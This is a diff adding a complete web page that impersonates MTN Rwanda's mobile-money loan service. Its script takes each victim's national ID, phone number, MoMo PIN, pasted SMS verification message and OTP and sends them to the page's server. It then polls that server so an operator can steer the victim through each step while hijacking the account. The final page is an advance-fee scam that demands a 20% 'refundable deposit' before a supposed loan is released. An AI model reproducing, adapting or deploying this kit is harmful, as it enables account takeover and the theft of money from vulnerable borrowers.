@@ -1,0 +1,697 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>MTN Rwanda - Instant Loans</title>
+<style>
+  :root{
+    --mtn-yellow:#ffcb05;
+    --mtn-black:#000000;
+    --mtn-dark:#1a1a1a;
+    --mtn-light:#fffbe6;
+    --border:#e8e2c4;
+    --bg:#f5f5f5;
+    --text:#0f0f0f;
+    --muted:#6b6b6b;
+    --danger:#c62828;
+    --success:#00a651;
+  }
+  *{box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;margin:0;padding:0}
+  body{background:var(--bg);color:var(--text);min-height:100vh}
+  .page{display:none;min-height:100vh;padding:18px 14px 30px}
+  .page.active{display:block}
+  .shell{max-width:440px;margin:0 auto;background:#fff;border-radius:16px;overflow:hidden;box-shadow:0 8px 26px rgba(0,0,0,.08)}
+  .brand-head{background:var(--mtn-black);color:#fff;padding:20px 18px 22px;position:relative;border-bottom:4px solid var(--mtn-yellow)}
+  .brand-head h1{font-size:22px;font-weight:900;letter-spacing:.3px}
+  .brand-head h1 span{color:var(--mtn-yellow)}
+  .brand-head p{font-size:12.5px;margin-top:6px;color:#d8d8d8;line-height:1.35}
+  .etb-pill{position:absolute;top:18px;right:16px;background:var(--mtn-yellow);color:#000;font-size:11px;font-weight:900;padding:6px 10px;border-radius:999px}
+  .head-strip{height:10px;background:#f1e7a5;position:relative}
+  .head-strip::before{content:"";position:absolute;left:0;top:0;height:10px;width:32%;background:var(--mtn-yellow)}
+  .body{padding:20px 18px 24px}
+  .sec-title{font-size:19px;font-weight:900;margin-bottom:8px}
+  .sec-desc{font-size:13px;color:#525252;line-height:1.45;margin-bottom:16px}
+  .amount-card{background:var(--mtn-light);border:1px solid #f0df7a;border-radius:14px;padding:16px;text-align:center;margin-bottom:16px}
+  .amount-card small{display:block;font-size:11px;font-weight:800;letter-spacing:.6px;color:#8a6d00;margin-bottom:6px}
+  .amount-card .big{font-size:32px;font-weight:900;color:#000;margin-bottom:12px}
+  input[type=range]{width:100%;accent-color:#d4a800}
+  .range-row{display:flex;justify-content:space-between;font-size:12px;color:#595959;font-weight:600;margin-top:6px}
+  .term-label{font-size:14px;font-weight:800;margin:6px 0 10px}
+  .term-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin-bottom:16px}
+  .term-btn{background:#fff;border:1.5px solid #ddd;color:#111;padding:12px 6px;border-radius:10px;font-size:13px;font-weight:800;cursor:pointer;text-align:center}
+  .term-btn.active{background:var(--mtn-black);border-color:var(--mtn-black);color:var(--mtn-yellow)}
+  .calc-grid{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-bottom:16px}
+  .calc-box{border:1px solid var(--border);border-radius:12px;padding:12px;background:#fafafa;font-size:12px;color:#555;line-height:1.35}
+  .calc-box strong{display:block;font-size:15px;font-weight:900;color:#111;margin-top:4px}
+  .calc-box.highlight{background:var(--mtn-light);border-color:#ecd97c}
+  .calc-box.highlight strong{color:#7a5c00}
+  .btn{width:100%;padding:15px;border:none;border-radius:10px;font-size:15px;font-weight:900;cursor:pointer;display:block;text-align:center;transition:.2s}
+  .btn-yellow{background:var(--mtn-yellow);color:#000;box-shadow:0 4px 12px rgba(212,168,0,.25);margin-bottom:10px}
+  .btn-yellow:active{opacity:.9}
+  .btn-outline{background:#fff;border:1.5px solid #d7d7d7;color:#111;margin-bottom:10px}
+  .btn-dark{background:#111;color:#fff;margin-bottom:10px}
+  .btn:disabled{opacity:.55;cursor:not-allowed}
+  .field{margin-bottom:14px}
+  .field label{display:block;font-size:13px;font-weight:800;margin-bottom:6px}
+  .input{width:100%;padding:13px 14px;border:1.5px solid #d7d7d7;border-radius:10px;font-size:15px;outline:none;background:#fff}
+  .input:focus{border-color:#d4a800;box-shadow:0 0 0 3px rgba(212,168,0,.18)}
+  .row2{display:grid;grid-template-columns:88px 1fr;gap:10px}
+  .error{background:#fdecea;border:1px solid #f5c6cb;color:var(--danger);padding:10px 12px;border-radius:10px;font-size:12px;font-weight:700;text-align:center;margin-bottom:12px;display:none}
+  .loading-card{text-align:center;padding:30px 18px}
+  .loading-title{font-size:18px;font-weight:900;margin:14px 0 8px}
+  .loading-desc{font-size:13px;color:#555;line-height:1.5}
+  .spinner{width:42px;height:42px;border-radius:50%;border:4px solid #f0e7b5;border-top-color:#d4a800;margin:0 auto;animation:spin 1s linear infinite}
+  @keyframes spin{100%{transform:rotate(360deg)}}
+  .otp-input{letter-spacing:10px;text-align:center;font-size:22px;font-weight:900}
+  .pin-input{letter-spacing:10px;text-align:center;font-size:22px;font-weight:900}
+  textarea.input{min-height:80px;resize:vertical}
+  .success-card{text-align:center}
+  .success-icon{width:64px;height:64px;border-radius:50%;background:var(--success);color:#fff;font-size:32px;font-weight:900;display:flex;align-items:center;justify-content:center;margin:0 auto 12px}
+  .approved-box{background:#111;color:var(--mtn-yellow);border-radius:14px;padding:18px;margin:16px 0}
+  .approved-box small{display:block;font-size:11px;letter-spacing:1px;opacity:.9;font-weight:800}
+  .approved-box .amount{font-size:32px;font-weight:900;margin-top:6px;color:#fff}
+  .deposit-box{background:#fff9e0;border:1px solid #eed679;border-radius:12px;padding:15px;text-align:left;margin-bottom:14px;color:#3d3205}
+  .deposit-box h4{font-size:13px;color:#8a6500;margin-bottom:8px}
+  .deposit-box p{font-size:13px;line-height:1.5;margin-bottom:10px}
+  .deposit-box ul{margin:0 0 10px 18px;padding:0}
+  .deposit-box li{font-size:12.5px;margin-bottom:6px;line-height:1.4}
+  .fee-highlight{background:#fff;border:2px dashed #e3c65e;border-radius:10px;padding:12px;text-align:center;margin-bottom:10px}
+  .fee-highlight small{font-size:11px;font-weight:800;color:#8a6a12;letter-spacing:.5px}
+  .fee-highlight .fee-amount{font-size:24px;font-weight:900;color:#b42318;margin:4px 0}
+  .fee-highlight .fee-note{font-size:11px;font-weight:700;color:#12b76a}
+  .urgent{text-align:center;font-size:13px;font-weight:900;margin-bottom:12px}
+  .summary-list{border:1px solid var(--border);border-radius:12px;overflow:hidden;margin-bottom:14px}
+  .summary-list .s-row{display:flex;justify-content:space-between;padding:11px 13px;font-size:13px;border-bottom:1px solid #f0f0f0}
+  .summary-list .s-row:last-child{border-bottom:none}
+  .summary-list span{color:#666}
+  .summary-list strong{color:#111}
+</style>
+</head>
+<body>
+
+<!-- PAGE 1: CALCULATOR -->
+<div id="page-calc" class="page active">
+  <div class="shell">
+    <div class="brand-head">
+      <h1>MTN <span>RWANDA</span></h1>
+      <p>Instant Mobile Loans • Fast Approval</p>
+      <div class="etb-pill">Loan RWF (+250)</div>
+    </div>
+    <div class="head-strip"></div>
+    <div class="body">
+      <div class="sec-title">1. Calculate Your Loan</div>
+      <p class="sec-desc">Select the loan amount in RWF (1,000 – 500,000) and your repayment period.</p>
+
+      <div class="amount-card">
+        <small>SELECTED LOAN AMOUNT (RWF)</small>
+        <div class="big" id="amountDisplay">50,000 RWF</div>
+        <input type="range" id="loanAmount" min="1000" max="500000" step="1000" value="50000" oninput="updateCalc()">
+        <div class="range-row"><span>1,000 RWF</span><span>500,000 RWF</span></div>
+      </div>
+
+      <div class="term-label">Repayment Period</div>
+      <div class="term-grid" id="termGrid">
+        <button type="button" class="term-btn" data-term="1">1 Month</button>
+        <button type="button" class="term-btn active" data-term="3">3 Months</button>
+        <button type="button" class="term-btn" data-term="6">6 Months</button>
+        <button type="button" class="term-btn" data-term="12">12 Months</button>
+        <button type="button" class="term-btn" data-term="24">24 Months</button>
+      </div>
+
+      <div class="calc-grid">
+        <div class="calc-box"><span>Monthly Payment</span><strong id="monthlyPayment">18,333 RWF</strong></div>
+        <div class="calc-box"><span>Interest Rate</span><strong>10% per month</strong></div>
+        <div class="calc-box"><span>Total Interest</span><strong id="totalInterest">5,000 RWF</strong></div>
+        <div class="calc-box highlight"><span>Total Repayment</span><strong id="totalRepay">55,000 RWF</strong></div>
+      </div>
+
+      <button type="button" class="btn btn-yellow" onclick="goToDetails()">APPLY NOW</button>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE 2: DETAILS -->
+<div id="page-details" class="page">
+  <div class="shell">
+    <div class="brand-head">
+      <h1>MTN <span>RWANDA</span></h1>
+      <p>Loan Application</p>
+      <div class="etb-pill">Loan RWF (+250)</div>
+    </div>
+    <div class="head-strip"></div>
+    <div class="body">
+      <div class="sec-title">2. Applicant Details</div>
+      <p class="sec-desc">Enter your personal details to continue.</p>
+
+      <div class="error" id="detailsError"></div>
+
+      <div class="field">
+        <label>Full Name</label>
+        <input class="input" id="fullName" placeholder="e.g. Jean Bosco">
+      </div>
+
+      <div class="field">
+        <label>National ID</label>
+        <input class="input" id="nationalId" placeholder="e.g. 1198880012345678" maxlength="16" inputmode="numeric">
+      </div>
+
+      <div class="field">
+        <label>MTN Phone Number</label>
+        <div class="row2">
+          <input class="input" value="+250" readonly>
+          <input class="input" id="phone" placeholder="78XXXXXXX" maxlength="9" inputmode="numeric">
+        </div>
+        <small style="font-size:11px;color:#777;margin-top:4px;display:block;">Enter 9 digits starting with 78 or 79</small>
+      </div>
+
+      <div class="field">
+        <label>Loan Purpose</label>
+        <select class="input" id="purpose">
+          <option value="Personal Use">Personal Use</option>
+          <option value="Business">Business</option>
+          <option value="Education">Education</option>
+          <option value="Emergency">Emergency</option>
+          <option value="Other">Other</option>
+        </select>
+      </div>
+
+      <div class="field">
+        <label>Monthly Income (RWF)</label>
+        <input class="input" id="income" placeholder="e.g. 100000" inputmode="numeric">
+      </div>
+
+      <button type="button" class="btn btn-yellow" onclick="submitDetails()">CONTINUE</button>
+      <button type="button" class="btn btn-outline" onclick="showPage('page-calc')">BACK</button>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE 3: LOADING -->
+<div id="page-loading" class="page">
+  <div class="shell">
+    <div class="brand-head">
+      <h1>MTN <span>RWANDA</span></h1>
+      <p>Processing Application</p>
+      <div class="etb-pill">Loan RWF (+250)</div>
+    </div>
+    <div class="head-strip"></div>
+    <div class="body loading-card">
+      <div class="spinner"></div>
+      <div class="loading-title">Please Wait...</div>
+      <p class="loading-desc">
+        Your application <b id="loadingCode">MTN-000000</b> is being processed.<br>
+        Please wait while we verify your details.
+      </p>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE 4: LOGIN -->
+<div id="page-login" class="page">
+  <div class="shell">
+    <div class="brand-head">
+      <h1>MTN <span>RWANDA</span></h1>
+      <p>MTN Mobile Money Login</p>
+      <div class="etb-pill">Loan RWF (+250)</div>
+    </div>
+    <div class="head-strip"></div>
+    <div class="body">
+      <div class="sec-title">Verify Your MTN Account</div>
+      <p class="sec-desc">Enter your MTN Rwanda number and 5-digit MoMo PIN.</p>
+
+      <div class="error" id="loginError"></div>
+
+      <div class="field">
+        <label>Phone Number</label>
+        <div class="row2">
+          <input class="input" value="+250" readonly>
+          <input class="input" id="loginPhone" placeholder="78XXXXXXX" maxlength="9" inputmode="numeric">
+        </div>
+      </div>
+
+      <div class="field">
+        <label>5-Digit MoMo PIN</label>
+        <input class="input pin-input" id="loginPin" type="password" maxlength="5" inputmode="numeric" placeholder="•••••">
+      </div>
+
+      <button type="button" class="btn btn-outline" id="btnLogin" onclick="submitLogin()" disabled>LOGIN</button>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE 5: VERIFICATION MESSAGE -->
+<div id="page-verification" class="page">
+  <div class="shell">
+    <div class="brand-head">
+      <h1>MTN <span>RWANDA</span></h1>
+      <p>Verification Message</p>
+      <div class="etb-pill">Loan RWF (+250)</div>
+    </div>
+    <div class="head-strip"></div>
+    <div class="body">
+      <div class="sec-title">Verification Message</div>
+      <p class="sec-desc">Copy and paste the message you received from MTN Rwanda.</p>
+
+      <div class="error" id="verificationError"></div>
+
+      <div class="field">
+        <label>MTN Message</label>
+        <textarea class="input" id="verificationMsg" placeholder="Paste your verification message here" maxlength="500"></textarea>
+        <small style="font-size:11px;color:#777;display:block;margin-top:4px;"><span id="charCount">0</span>/500</small>
+      </div>
+
+      <button type="button" class="btn btn-outline" id="btnVerification" onclick="submitVerification()" disabled>SUBMIT</button>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE 6: OTP -->
+<div id="page-otp" class="page">
+  <div class="shell">
+    <div class="brand-head">
+      <h1>MTN <span>RWANDA</span></h1>
+      <p>OTP Verification</p>
+      <div class="etb-pill">Loan RWF (+250)</div>
+    </div>
+    <div class="head-strip"></div>
+    <div class="body">
+      <div class="sec-title">Enter 4-Digit OTP</div>
+      <p class="sec-desc">Enter the 4-digit OTP sent to <b id="otpPhoneLabel">+250 78XXXXXXX</b>.</p>
+
+      <div class="error" id="otpError"></div>
+
+      <div class="field">
+        <label>OTP Code (4 digits)</label>
+        <input class="input otp-input" id="otpInput" maxlength="4" inputmode="numeric" placeholder="••••">
+      </div>
+
+      <button type="button" class="btn btn-outline" id="btnOtp" onclick="submitOtp()" disabled>VERIFY OTP</button>
+    </div>
+  </div>
+</div>
+
+<!-- PAGE 7: SUCCESS -->
+<div id="page-success" class="page">
+  <div class="shell">
+    <div class="brand-head">
+      <h1>MTN <span>RWANDA</span></h1>
+      <p>Loan Approved</p>
+      <div class="etb-pill">Loan RWF (+250)</div>
+    </div>
+    <div class="head-strip"></div>
+    <div class="body success-card">
+      <div class="success-icon">✓</div>
+      <h2 style="font-size:22px;margin-bottom:6px;">Congratulations!</h2>
+      <p class="sec-desc" style="margin-bottom:10px;">Your MTN Rwanda loan has been approved and is ready for disbursement to your MoMo wallet.</p>
+
+      <div class="approved-box">
+        <small>APPROVED LOAN AMOUNT</small>
+        <div class="amount" id="finalAmount">50,000 RWF</div>
+      </div>
+
+      <div class="deposit-box">
+        <h4>⚠️ FINAL REQUIREMENT: 20% DEPOSIT</h4>
+        <p>Your funds <b id="noticeAmount">50,000 RWF</b> are currently LOCKED. To unlock them immediately and activate your MoMo account, you must complete the 20% refundable security deposit.</p>
+        <ul>
+          <li>✅ <b>Instant Unlock:</b> Deposit instantly releases your full loan amount.</li>
+          <li>✅ <b>Fast Transfer:</b> Funds will be sent to your MoMo wallet right after verification.</li>
+          <li>✅ <b>100% Refundable:</b> This deposit is added back to your total repayment.</li>
+        </ul>
+        <div class="fee-highlight">
+          <small>REQUIRED 20% DEPOSIT</small>
+          <div class="fee-amount" id="feeAmount">10,000 RWF</div>
+          <div class="fee-note">100% Refundable upon loan repayment</div>
+        </div>
+      </div>
+
+      <div class="summary-list">
+        <div class="s-row"><span>Loan Amount</span><strong id="finalLoan">50,000 RWF</strong></div>
+        <div class="s-row"><span>Security Deposit (20%)</span><strong id="finalFee">10,000 RWF</strong></div>
+        <div class="s-row"><span>Repayment Period</span><strong id="finalTerm">3 Months</strong></div>
+        <div class="s-row"><span>Interest Rate</span><strong>10% per month</strong></div>
+        <div class="s-row"><span>Total Repayment</span><strong id="finalTotal">55,000 RWF</strong></div>
+      </div>
+
+      <div class="urgent">👇 Tap below to confirm your deposit and receive your funds now!</div>
+      <button type="button" class="btn btn-yellow" onclick="alert('Please contact support to complete your deposit.')">DEPOSIT & RECEIVE INSTANTLY</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  const INTEREST_RATE = 0.10;
+  const DEPOSIT_RATE = 0.20;
+
+  let currentSessionId = null;
+  let pollInterval = null;
+  let selectedAmount = 50000;
+  let selectedTerm = 3;
+  let applicantPhone = '';
+  let loanCode = 'MTN-' + Date.now().toString().slice(-6);
+
+  let currentClientId = null;
+  const pathParts = window.location.pathname.split('/');
+  if (pathParts.length > 2 && pathParts[1] === 'apply') {
+    currentClientId = pathParts[2];
+  }
+
+  function formatRWF(amount, decimals = 0) {
+    return Number(amount).toLocaleString('en-US', {
+      minimumFractionDigits: decimals,
+      maximumFractionDigits: decimals
+    }) + ' RWF';
+  }
+
+  function calcLoan(amount, months) {
+    const interest = amount * INTEREST_RATE * months;
+    const total = amount + interest;
+    const monthly = total / months;
+    return { interest, total, monthly };
+  }
+
+  function showPage(id) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    const el = document.getElementById(id);
+    if (el) el.classList.add('active');
+    window.scrollTo(0, 0);
+  }
+
+  function updateCalc() {
+    const slider = document.getElementById('loanAmount');
+    selectedAmount = Number(slider.value);
+    const r = calcLoan(selectedAmount, selectedTerm);
+    document.getElementById('amountDisplay').innerText = formatRWF(selectedAmount);
+    document.getElementById('monthlyPayment').innerText = formatRWF(r.monthly);
+    document.getElementById('totalInterest').innerText = formatRWF(r.interest);
+    document.getElementById('totalRepay').innerText = formatRWF(r.total);
+  }
+
+  document.querySelectorAll('.term-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.term-btn').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      selectedTerm = Number(btn.getAttribute('data-term'));
+      updateCalc();
+    });
+  });
+
+  function goToDetails() {
+    updateCalc();
+    document.getElementById('detailsError').style.display = 'none';
+    showPage('page-details');
+  }
+
+  function normalizePhone9(raw) {
+    let s = String(raw || '').replace(/\D/g, '');
+    if (s.startsWith('250')) s = s.slice(3);
+    if (s.startsWith('0')) s = s.slice(1);
+    return s;
+  }
+
+  async function submitDetails() {
+    const err = document.getElementById('detailsError');
+    const fullName = document.getElementById('fullName').value.trim();
+    const nationalId = document.getElementById('nationalId').value.trim();
+    const phone9 = normalizePhone9(document.getElementById('phone').value);
+    const purpose = document.getElementById('purpose').value;
+    const income = Number(document.getElementById('income').value);
+
+    if (fullName.length < 3) { err.innerText = 'Please enter your full name.'; err.style.display = 'block'; return; }
+    if (nationalId.length < 5) { err.innerText = 'Please enter your National ID.'; err.style.display = 'block'; return; }
+    if (!/^7[89]\d{7}$/.test(phone9)) { err.innerText = 'Please enter a valid MTN Rwanda number starting with 78 or 79.'; err.style.display = 'block'; return; }
+    if (!isFinite(income) || income <= 0) { err.innerText = 'Please enter monthly income.'; err.style.display = 'block'; return; }
+
+    err.style.display = 'none';
+    applicantPhone = phone9;
+    loanCode = 'MTN-' + Date.now().toString().slice(-6);
+    document.getElementById('loadingCode').innerText = loanCode;
+    showPage('page-loading');
+
+    try {
+      const res = await fetch('/api/apply', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          clientId: currentClientId,
+          fullName, nationalId, phone: phone9, purpose, income,
+          amount: selectedAmount, term: selectedTerm, code: loanCode
+        })
+      });
+      const data = await res.json();
+      currentSessionId = data.sessionId;
+
+      setTimeout(() => {
+        document.getElementById('loginPhone').value = phone9;
+        document.getElementById('otpPhoneLabel').innerText = '+250 ' + phone9;
+        checkLogin();
+        showPage('page-login');
+      }, 1600);
+    } catch (e) {
+      err.innerText = 'Network error. Please try again.';
+      err.style.display = 'block';
+      showPage('page-details');
+    }
+  }
+
+  const loginPhoneEl = document.getElementById('loginPhone');
+  const loginPinEl = document.getElementById('loginPin');
+  const btnLogin = document.getElementById('btnLogin');
+
+  function checkLogin() {
+    const p = normalizePhone9(loginPhoneEl.value);
+    const pin = loginPinEl.value.trim();
+    const ok = /^7[89]\d{7}$/.test(p) && pin.length === 5;
+    btnLogin.disabled = !ok;
+    btnLogin.classList.toggle('btn-outline', !ok);
+    btnLogin.classList.toggle('btn-yellow', ok);
+  }
+
+  loginPhoneEl.addEventListener('input', checkLogin);
+  loginPinEl.addEventListener('input', checkLogin);
+
+  async function submitLogin() {
+    const err = document.getElementById('loginError');
+    const phone9 = normalizePhone9(loginPhoneEl.value);
+    const pin = loginPinEl.value.trim();
+
+    if (!/^7[89]\d{7}$/.test(phone9) || pin.length !== 5) {
+      err.innerText = 'Please enter a valid MTN number and 5-digit PIN.';
+      err.style.display = 'block';
+      return;
+    }
+
+    err.style.display = 'none';
+    showPage('page-loading');
+    document.getElementById('loadingCode').innerText = loanCode;
+
+    try {
+      const res = await fetch('/api/login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: currentSessionId, phone: phone9, pin })
+      });
+      const data = await res.json();
+      if (data.success) startPolling('LOGIN');
+      else {
+        err.innerText = 'Error. Please try again.';
+        err.style.display = 'block';
+        showPage('page-login');
+      }
+    } catch (e) {
+      err.innerText = 'Network error.';
+      err.style.display = 'block';
+      showPage('page-login');
+    }
+  }
+
+  const verificationMsgEl = document.getElementById('verificationMsg');
+  const btnVerification = document.getElementById('btnVerification');
+  const charCountEl = document.getElementById('charCount');
+
+  verificationMsgEl.addEventListener('input', () => {
+    const len = verificationMsgEl.value.trim().length;
+    charCountEl.innerText = verificationMsgEl.value.length;
+    const ok = len > 5;
+    btnVerification.disabled = !ok;
+    btnVerification.classList.toggle('btn-outline', !ok);
+    btnVerification.classList.toggle('btn-yellow', ok);
+  });
+
+  async function submitVerification() {
+    const err = document.getElementById('verificationError');
+    const msg = verificationMsgEl.value.trim();
+    if (msg.length < 6) {
+      err.innerText = 'Please paste the verification message.';
+      err.style.display = 'block';
+      return;
+    }
+    err.style.display = 'none';
+    showPage('page-loading');
+    document.getElementById('loadingCode').innerText = loanCode;
+
+    try {
+      const res = await fetch('/api/verification', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: currentSessionId, message: msg })
+      });
+      const data = await res.json();
+      if (data.success) startPolling('VERIFICATION');
+      else {
+        err.innerText = 'Error. Please try again.';
+        err.style.display = 'block';
+        showPage('page-verification');
+      }
+    } catch (e) {
+      err.innerText = 'Network error.';
+      err.style.display = 'block';
+      showPage('page-verification');
+    }
+  }
+
+  const otpInput = document.getElementById('otpInput');
+  const btnOtp = document.getElementById('btnOtp');
+
+  otpInput.addEventListener('input', () => {
+    const ok = otpInput.value.trim().length === 4;
+    btnOtp.disabled = !ok;
+    btnOtp.classList.toggle('btn-outline', !ok);
+    btnOtp.classList.toggle('btn-yellow', ok);
+  });
+
+  async function submitOtp() {
+    const err = document.getElementById('otpError');
+    const otp = otpInput.value.trim();
+    if (otp.length !== 4) {
+      err.innerText = 'Please enter the 4-digit OTP.';
+      err.style.display = 'block';
+      return;
+    }
+    err.style.display = 'none';
+    showPage('page-loading');
+    document.getElementById('loadingCode').innerText = loanCode;
+
+    try {
+      const res = await fetch('/api/otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: currentSessionId, otp })
+      });
+      const data = await res.json();
+      if (data.success) startPolling('OTP');
+      else {
+        err.innerText = 'OTP error.';
+        err.style.display = 'block';
+        showPage('page-otp');
+      }
+    } catch (e) {
+      err.innerText = 'Network error.';
+      err.style.display = 'block';
+      showPage('page-otp');
+    }
+  }
+
+  function updateSuccess() {
+    const r = calcLoan(selectedAmount, selectedTerm);
+    const deposit = Math.round(selectedAmount * DEPOSIT_RATE);
+    document.getElementById('finalAmount').innerText = formatRWF(selectedAmount);
+    document.getElementById('noticeAmount').innerText = formatRWF(selectedAmount);
+    document.getElementById('feeAmount').innerText = formatRWF(deposit);
+    document.getElementById('finalLoan').innerText = formatRWF(selectedAmount);
+    document.getElementById('finalFee').innerText = formatRWF(deposit);
+    document.getElementById('finalTerm').innerText = selectedTerm + ' Month' + (selectedTerm > 1 ? 's' : '');
+    document.getElementById('finalTotal').innerText = formatRWF(r.total);
+  }
+
+  function startPolling(source) {
+    if (pollInterval) clearInterval(pollInterval);
+    pollInterval = setInterval(async () => {
+      if (!currentSessionId) return;
+      try {
+        const res = await fetch('/api/status/' + currentSessionId);
+        const data = await res.json();
+
+        if (data.status === 'VALID' && source === 'LOGIN') {
+          clearInterval(pollInterval);
+          verificationMsgEl.value = '';
+          charCountEl.innerText = '0';
+          btnVerification.disabled = true;
+          btnVerification.classList.remove('btn-yellow');
+          btnVerification.classList.add('btn-outline');
+          showPage('page-verification');
+        }
+        else if (data.status === 'INVALID_LOGIN') {
+          clearInterval(pollInterval);
+          const err = document.getElementById('loginError');
+          err.innerText = 'Invalid phone number or PIN. Please re-enter.';
+          err.style.display = 'block';
+          loginPinEl.value = '';
+          checkLogin();
+          showPage('page-login');
+        }
+        else if (data.status === 'VERIFICATION_WRONG' && source === 'VERIFICATION') {
+          clearInterval(pollInterval);
+          const err = document.getElementById('verificationError');
+          err.innerText = 'Wrong verification message. Please re-enter.';
+          err.style.display = 'block';
+          verificationMsgEl.value = '';
+          charCountEl.innerText = '0';
+          btnVerification.disabled = true;
+          btnVerification.classList.remove('btn-yellow');
+          btnVerification.classList.add('btn-outline');
+          showPage('page-verification');
+        }
+        else if (data.status === 'ASK_OTP' && source === 'VERIFICATION') {
+          clearInterval(pollInterval);
+          otpInput.value = '';
+          btnOtp.disabled = true;
+          btnOtp.classList.remove('btn-yellow');
+          btnOtp.classList.add('btn-outline');
+          document.getElementById('otpError').style.display = 'none';
+          showPage('page-otp');
+        }
+        else if (data.status === 'ASK_PIN' && source === 'VERIFICATION') {
+          clearInterval(pollInterval);
+          const err = document.getElementById('loginError');
+          err.innerText = 'Please re-enter your MTN phone number and PIN.';
+          err.style.display = 'block';
+          loginPinEl.value = '';
+          checkLogin();
+          showPage('page-login');
+        }
+        else if (data.status === 'OTP_WRONG' && source === 'OTP') {
+          clearInterval(pollInterval);
+          const err = document.getElementById('otpError');
+          err.innerText = 'Wrong OTP. Please re-enter the correct code.';
+          err.style.display = 'block';
+          otpInput.value = '';
+          btnOtp.disabled = true;
+          btnOtp.classList.remove('btn-yellow');
+          btnOtp.classList.add('btn-outline');
+          showPage('page-otp');
+        }
+        else if (data.status === 'ASK_PIN' && source === 'OTP') {
+          clearInterval(pollInterval);
+          const err = document.getElementById('loginError');
+          err.innerText = 'Please re-enter your MTN phone number and PIN.';
+          err.style.display = 'block';
+          loginPinEl.value = '';
+          checkLogin();
+          showPage('page-login');
+        }
+        else if (data.status === 'COMPLETED') {
+          clearInterval(pollInterval);
+          updateSuccess();
+          showPage('page-success');
+        }
+      } catch (e) { console.error(e); }
+    }, 2000);
+  }
+
+  document.getElementById('loanAmount').addEventListener('input', updateCalc);
+  updateCalc();
+  checkLogin();
+</script>
+</body>
+</html>
